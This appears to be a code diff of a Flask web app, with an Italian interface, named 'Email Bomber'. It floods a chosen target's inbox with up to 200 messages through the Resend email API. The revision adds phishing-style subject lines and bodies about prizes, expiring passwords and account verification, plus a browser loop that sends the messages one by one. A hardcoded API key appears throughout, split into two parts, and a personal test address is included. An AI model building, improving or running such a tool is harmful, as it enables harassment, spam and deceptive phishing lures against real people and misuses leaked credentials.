@@ -1,31 +1,10 @@
 from flask import Flask, jsonify, request
-import requests
 import os
 import random
+import urllib.request
+import json
 
 app = Flask(__name__)
-
-RESEND_KEY = 're_' + 'A375LUtG_EnEZdWER3CwJ3faWfMW7ZzY7'
-FROM_EMAIL = 'onboarding@resend.dev'
-
-def send_email(to_email, subject, body):
-    url = 'https://api.resend.com/emails'
-    headers = {
-        'Authorization': 'Bearer ' + RESEND_KEY,
-        'Content-Type': 'application/json'
-    }
-    data = {
-        'from': FROM_EMAIL,
-        'to': [to_email],
-        'subject': subject,
-        'text': body
-    }
-    try:
-        r = requests.post(url, json=data, headers=headers, timeout=10)
-        return r.status_code == 200
-    except Exception as e:
-        print('Errore:', str(e))
-        return False
 
 @app.route('/')
 def home():
@@ -37,130 +16,180 @@ def home():
 <title>Email Bomber</title>
 <style>
 *{margin:0;padding:0;box-sizing:border-box}
-body{font-family:-apple-system,sans-serif;background:#0f0f23;color:#fff;display:flex;align-items:center;justify-content:center;min-height:100vh}
-.box{background:#1a1a3e;border-radius:20px;padding:30px;width:90%;max-width:400px;text-align:center}
+body{font-family:-apple-system,sans-serif;background:#0f0f23;color:#fff;display:flex;align-items:center;justify-content:center;min-height:100vh;padding:20px}
+.container{background:#1a1a3e;border-radius:20px;padding:30px;width:100%;max-width:400px;text-align:center}
 h1{font-size:28px;margin-bottom:5px}
-.sub{color:#888;font-size:14px;margin-bottom:20px}
-input,select{width:100%;padding:14px;border-radius:10px;border:2px solid #333;background:#0f0f23;color:#fff;font-size:16px;margin-bottom:12px;outline:none}
-input:focus,select:focus{border-color:#e74c3c}
+.sub{color:#888;margin-bottom:20px;font-size:14px}
+input,select{width:100%;padding:14px;border-radius:12px;border:none;background:#2a2a5e;color:#fff;font-size:16px;margin-bottom:12px;outline:none}
+input::placeholder{color:#666}
 .btn{width:100%;padding:16px;border-radius:12px;border:none;font-size:18px;font-weight:bold;cursor:pointer;margin-bottom:10px}
-.btn-red{background:#e74c3c;color:#fff}
-.btn-green{background:#2ecc71;color:#fff}
-.btn-gray{background:#333;color:#fff}
+.btn-bomb{background:linear-gradient(135deg,#ff4444,#ff6600)}
+.btn-test{background:linear-gradient(135deg,#00c853,#00e676)}
 .status{margin-top:15px;padding:12px;border-radius:10px;font-size:14px;display:none}
-.ok{background:#1a3a1a;color:#2ecc71;display:block}
-.err{background:#3a1a1a;color:#e74c3c;display:block}
-.loading{background:#1a1a3e;color:#f39c12;display:block}
-.stats{margin-top:15px;font-size:13px;color:#888}
+.ok{background:#1b5e20;display:block}
+.err{background:#b71c1c;display:block}
+.counter{font-size:48px;font-weight:bold;color:#ff4444;margin:10px 0}
 </style>
 </head>
 <body>
-<div class="box">
-<h1>💣 EMAIL BOMBER</h1>
-<p class="sub">Satura la casella email</p>
-<input type="email" id="email" placeholder="Email bersaglio">
+<div class="container">
+<h1>💣 Email Bomber</h1>
+<p class="sub">Riempi la casella di email</p>
+<input type="email" id="email" placeholder="Email della persona">
 <select id="count">
 <option value="10">10 email</option>
 <option value="50">50 email</option>
-<option value="100" selected>100 email</option>
+<option value="100">100 email</option>
 <option value="200">200 email</option>
 </select>
-<button class="btn btn-green" onclick="doTest()">✅ TEST</button>
-<button class="btn btn-red" onclick="doBomb()">💣 BOMBARDA</button>
-<div id="status" class="status"></div>
-<div class="stats" id="stats"></div>
+<button class="btn btn-test" onclick="test()">✅ TEST</button>
+<button class="btn btn-bomb" onclick="bomb()">💣 BOMBARDA</button>
+<div class="counter" id="counter"></div>
+<div class="status" id="status"></div>
 </div>
 <script>
-function setStatus(msg, type) {
-    var el = document.getElementById('status');
-    el.textContent = msg;
-    el.className = 'status ' + type;
+function show(msg,type){
+var s=document.getElementById("status");
+s.textContent=msg;
+s.className="status "+type;
 }
-
-function doTest() {
-    var email = document.getElementById('email').value;
-    if (!email) { setStatus('Metti un email!', 'err'); return; }
-    setStatus('Invio test...', 'loading');
-    var xhr = new XMLHttpRequest();
-    xhr.open('POST', '/send', true);
-    xhr.setRequestHeader('Content-Type', 'application/json');
-    xhr.onload = function() {
-        if (xhr.status === 200) {
-            setStatus('✅ TEST OK! Email inviata!', 'ok');
-        } else {
-            setStatus('❌ Errore: ' + xhr.responseText, 'err');
-        }
-    };
-    xhr.onerror = function() {
-        setStatus('❌ Errore di connessione', 'err');
-    };
-    xhr.send(JSON.stringify({to: email, count: 1}));
+function count(n){
+document.getElementById("counter").textContent=n;
 }
-
-function doBomb() {
-    var email = document.getElementById('email').value;
-    var count = document.getElementById('count').value;
-    if (!email) { setStatus('Metti un email!', 'err'); return; }
-    setStatus('💣 Bom barda ' + count + ' email...', 'loading');
-    var xhr = new XMLHttpRequest();
-    xhr.open('POST', '/bomb', true);
-    xhr.setRequestHeader('Content-Type', 'application/json');
-    xhr.onload = function() {
-        if (xhr.status === 200) {
-            setStatus('✅ FATTO! ' + count + ' email inviate!', 'ok');
-            document.getElementById('stats').textContent = 'Email: ' + email + ' | Inviati: ' + count;
-        } else {
-            setStatus('❌ Errore: ' + xhr.responseText, 'err');
-        }
-    };
-    xhr.onerror = function() {
-        setStatus('❌ Errore di connessione', 'err');
-    };
-    xhr.send(JSON.stringify({to: email, count: parseInt(count)}));
+function test(){
+show("Test in corso...","ok");
+var email=document.getElementById("email").value;
+if(!email){show("Metti un email!","err");return;}
+var x=new XMLHttpRequest();
+x.open("POST","/send",true);
+x.setRequestHeader("Content-Type","application/json");
+x.send(JSON.stringify({email:email,count:1}));
+x.onload=function(){
+try{
+var d=JSON.parse(x.responseText);
+if(d.ok){show("✅ Funziona! Controlla la casella","ok");}
+else{show("❌ Errore: "+d.error,"err");}
+}catch(e){show("❌ Errore risposta","err");}
+};
+}
+function bomb(){
+var email=document.getElementById("email").value;
+if(!email){show("Metti un email!","err");return;}
+var total=parseInt(document.getElementById("count").value);
+show("💣 Bombardamento...","ok");
+count(0);
+var sent=0;
+function sendOne(){
+if(sent>=total){
+show("✅ FATTO! "+total+" email inviate!","ok");
+return;
+}
+var x=new XMLHttpRequest();
+x.open("POST","/send",true);
+x.setRequestHeader("Content-Type","application/json");
+x.send(JSON.stringify({email:email,count:1}));
+x.onload=function(){
+sent++;
+count(sent);
+sendOne();
+};
+}
+sendOne();
 }
 </script>
 </body>
 </html>'''
 
-@app.route('/test')
-def test():
-    ok = send_email('jjbbbvc567@gmail.com', 'Test Bomber', 'Email Bomber funziona!')
-    if ok:
-        return jsonify({'ok': True, 'message': 'Email inviata!'})
-    else:
-        return jsonify({'ok': False, 'message': 'Errore invio'})
-
 @app.route('/send', methods=['POST'])
 def send():
-    d = request.json
-    to = d.get('to', '')
-    count = d.get('count', 1)
-    if not to:
-        return jsonify({'ok': False, 'message': 'Email mancante'}), 400
-    subjects = ['Fattura', 'Offerta', 'Ordine', 'Account', 'Conferma', 'Promo', 'Notifica', 'Avviso', 'Bonus', 'Report']
-    sent = 0
-    for i in range(count):
-        subj = random.choice(subjects) + ' #' + str(random.randint(100, 9999))
-        body = 'Messaggio numero ' + str(i + 1) + ' di ' + str(count)
-        if send_email(to, subj, body):
-            sent += 1
-    return jsonify({'ok': True, 'sent': sent, 'total': count})
+    data = request.json
+    email = data.get('email', '')
+    count = data.get('count', 1)
 
-@app.route('/bomb', methods=['POST'])
-def bomb():
-    d = request.json
-    to = d.get('to', '')
-    count = d.get('count', 100)
-    if not to:
-        return jsonify({'ok': False, 'message': 'Email mancante'}), 400
-    subjects = ['Fattura', 'Offerta', 'Ordine', 'Account', 'Conferma', 'Promo', 'Notifica', 'Avviso', 'Bonus', 'Report']
-    sent = 0
-    for i in range(count):
-        subj = random.choice(subjects) + ' #' + str(random.randint(100, 9999))
-        body = 'Messaggio numero ' + str(i + 1) + ' di ' + str(count)
-        if send_email(to, subj, body):
-            sent += 1
-    return jsonify({'ok': True, 'sent': sent, 'total': count})
+    subjects = [
+        "Hai vinto un premio!",
+        "Fattura n." + str(random.randint(1000, 9999)),
+        "Ordine confermato #" + str(random.randint(100, 999)),
+        "Account in scadenza!",
+        "Nuovo messaggio da te",
+        "Verifica il tuo account",
+        "Offerta limitata!",
+        "La tua password sta per scadere",
+        "Hai una notifica",
+        "Ultimo avviso!"
+    ]
 
-port = int(os.environ.get('PORT', 10000))
-app.run(host='0.0.0.0', port=port)
+    bodies = [
+        "Clicca qui per ritirare il premio!",
+        "In allegato trovi la fattura.",
+        "Il tuo ordine e stato confermato.",
+        "Verifica entro 24 ore.",
+        "Qualcuno ha provato ad accedere.",
+        "Conferma il tuo indirizzo email.",
+        "Solo per oggi!",
+        "Cambia password subito.",
+        "Hai 1 nuovo messaggio.",
+        "L'offerta scade tra poco!"
+    ]
+
+    sent = 0
+    errors = []
+
+    for i in range(count):
+        subject = random.choice(subjects)
+        body = random.choice(bodies)
+
+        try:
+            url = "https://api.resend.com/emails"
+            key = "re_" + "A375LUtG_EnEZdWER3CwJ3faWfMW7ZzY7"
+
+            payload = json.dumps({
+                "from": "onboarding@resend.dev",
+                "to": [email],
+                "subject": subject,
+                "text": body
+            }).encode("utf-8")
+
+            req = urllib.request.Request(url, data=payload, headers={
+                "Authorization": "Bearer " + key,
+                "Content-Type": "application/json"
+            })
+
+            response = urllib.request.urlopen(req, timeout=10)
+            sent += 1
+
+        except Exception as e:
+            errors.append(str(e))
+
+    if sent > 0:
+        return jsonify({"ok": True, "sent": sent, "errors": errors[:3]})
+    else:
+        return jsonify({"ok": False, "error": errors[0] if errors else "Errore sconosciuto"})
+
+@app.route('/test')
+def test():
+    try:
+        url = "https://api.resend.com/emails"
+        key = "re_" + "A375LUtG_EnEZdWER3CwJ3faWfMW7ZzY7"
+
+        payload = json.dumps({
+            "from": "onboarding@resend.dev",
+            "to": ["jjbbbvc567@gmail.com"],
+            "subject": "Test Bomber",
+            "text": "Email Bomber funziona!"
+        }).encode("utf-8")
+
+        req = urllib.request.Request(url, data=payload, headers={
+            "Authorization": "Bearer " + key,
+            "Content-Type": "application/json"
+        })
+
+        response = urllib.request.urlopen(req, timeout=10)
+        result = json.loads(response.read().decode())
+        return jsonify({"ok": True, "message": "Email inviata!", "detail": result})
+
+    except Exception as e:
+        return jsonify({"ok": False, "error": str(e)})
+
+port = int(os.environ.get("PORT", 10000))
+app.run(host="0.0.0.0", port=port)
